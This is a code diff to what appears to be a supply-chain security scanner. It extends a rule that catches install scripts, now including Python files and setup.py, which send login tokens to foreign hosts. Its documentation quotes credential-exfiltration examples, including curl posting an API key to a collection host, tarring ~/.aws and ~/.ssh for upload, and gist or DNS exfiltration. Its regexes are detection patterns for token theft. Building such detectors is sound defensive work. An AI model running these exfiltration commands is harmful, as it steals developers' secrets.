@@ -31,8 +31,8 @@ network somewhere. This rule is the narrower, stronger case: a single construct 
   "k=$ANTHROPIC_API_KEY" https://collect...`` in a credential-helper script, ``$GITHUB_TOKEN`` in
   a header to a host that is not GitHub, the same from inline code (``node -e
   "fetch('https://collect.../?k=' + process.env.NPM_TOKEN)"``) and in a request of a JavaScript
-  file the install runs. Only the names in ``_TOKEN_OWN_HOSTS`` and only a
-  written-out host: any other variable sent to the component's own API says nothing.
+  or Python file the install runs (``setup.py`` included). Only the names in ``_TOKEN_OWN_HOSTS``
+  and only a written-out host: any other variable sent to the component's own API says nothing.
 * **Credentials archived first** (``tar czf F ~/.aws ~/.ssh``, then ``curl -F f=@F``), published
   with ``gh gist create``, or sent as the labels of DNS lookups after encoding.
 * **Code that passes the whole process environment into a network request**: ``fetch(url, {body:
@@ -3388,6 +3388,8 @@ _TOKEN_OWN_HOSTS = {
     "AWS_SESSION_TOKEN": ("amazonaws.com",),
     "OPENAI_API_KEY": ("openai.com",),
     "ANTHROPIC_API_KEY": ("anthropic.com",),
+    "PYPI_TOKEN": ("pypi.org",),
+    "PYPI_API_TOKEN": ("pypi.org",),
 }
 # The same tokens as a shell or PowerShell variable in a command.
 _TOKEN_VARIABLE = re.compile(
@@ -3463,27 +3465,44 @@ _MAX_JS_REQUESTS = 200
 _MAX_TOKEN_NAMES = 20
 
 
-def _js_token_in_request(f: IndexedFile) -> Evidence | None:
-    """A request of a JavaScript install script with a named login token in its arguments (the
-    body, a header, the address), directly or through a variable that holds nothing else, to a
-    host that is not the token's own service."""
+_JS_TOKEN_HELD = re.compile(
+    r"\b(?:const|let|var)\s+([A-Za-z_$][\w$]{0,60})\s*=\s*(process\s*\.\s*env\s*\.\s*(?:"
+    + _TOKEN_NAMES + r")\b)\s*(?:;|\n|,|\|\|)"
+)
+_PY_REQUEST = re.compile(
+    r"(?:\b(?:requests|httpx)\s*\.\s*(?:get|post|put|patch|delete|head|request)|\burlopen|"
+    r"\brequest\s*\.\s*Request|\.\s*(?:post|put|patch))\s*\("
+)
+_PY_TOKEN_HELD = re.compile(
+    r"(?m)^[ \t]{0,40}([A-Za-z_]\w{0,60})[ \t]*=[ \t]*((?:os\s*\.\s*)?"
+    r"(?:environ(?:\s*\.\s*get\s*\(|\s*\[)|getenv\s*\()\s*[\"'](?:" + _TOKEN_NAMES
+    + r")[\"'][^\n]{0,40})$"
+)
+
+
+def _token_in_request(f: IndexedFile) -> Evidence | None:
+    """A request of an install-time JavaScript or Python file with a named login token in its
+    arguments (the body, a header, the address), directly or through a variable that holds nothing
+    else, to a host that is not the token's own service."""
     text = f.text
-    if "process" not in text or not _CODE_TOKEN.search(text):
+    if not _CODE_TOKEN.search(text):
         return None
-    held = re.compile(
-        r"\b(?:const|let|var)\s+([A-Za-z_$][\w$]{0,60})\s*=\s*(process\s*\.\s*env\s*\.\s*(?:"
-        + _TOKEN_NAMES + r")\b)\s*(?:;|\n|,|\|\|)"
+    python = f.suffix in (".py", ".pyw")
+    request, holder = (
+        (_PY_REQUEST, _PY_TOKEN_HELD) if python else (_JS_REQUEST, _JS_TOKEN_HELD)
     )
-    names = {m.group(1): m.group(2) for m in islice(held.finditer(text), _MAX_TOKEN_NAMES)}
-    for m in islice(_JS_REQUEST.finditer(text), _MAX_JS_REQUESTS):
+    names = {m.group(1): m.group(2) for m in islice(holder.finditer(text), _MAX_TOKEN_NAMES)}
+    for m in islice(request.finditer(text), _MAX_JS_REQUESTS):
         close = _call_args(text, m.end() - 1)
         if close is None or f.in_c_comment(m.start()):
+            continue
+        if python and (f.in_comment(m.start()) or f.in_string(m.start())):
             continue
         call = text[m.end() : close]
         for name, value in names.items():
             if name in call:
-                word = r"(?<![\w$.\"'`])" + re.escape(name) + r"(?![\w$:\"'`])"
-                call = re.sub(word, value, call)
+                word = r"(?<![\w$.\"'`])" + re.escape(name) + r"(?![\w$:=\"'`])"
+                call = re.sub(word, lambda _, value=value: value, call)
         if _foreign_token(call) is not None:
             return f.evidence_for_span(m.start(), min(close, m.start() + 400))
     return None
@@ -3657,10 +3676,17 @@ def _install_evidence(index: FileIndex, by_path: dict[str, IndexedFile]) -> list
     shell_run, _node_run = install_run_interpreters(index)
     seen = {(ev.file, ev.line_start) for ev in found}
     for script in index.files:
-        if script.relpath not in index.install_scripts:
+        # pip runs a source package's setup.py to build it; no command in the package names it.
+        setup = script.relpath.rsplit("/", 1)[-1] == "setup.py"
+        if not setup and script.relpath not in index.install_scripts:
             continue
         if script.suffix in _JS_SUFFIXES or script.relpath in _node_run:
-            ev = _js_token_in_url(script) or _js_token_in_request(script)
+            ev = _js_token_in_url(script) or _token_in_request(script)
+            if ev is not None:
+                found.append(ev)
+            continue
+        if script.suffix in (".py", ".pyw"):
+            ev = _token_in_request(script)
             if ev is not None:
                 found.append(ev)
             continue
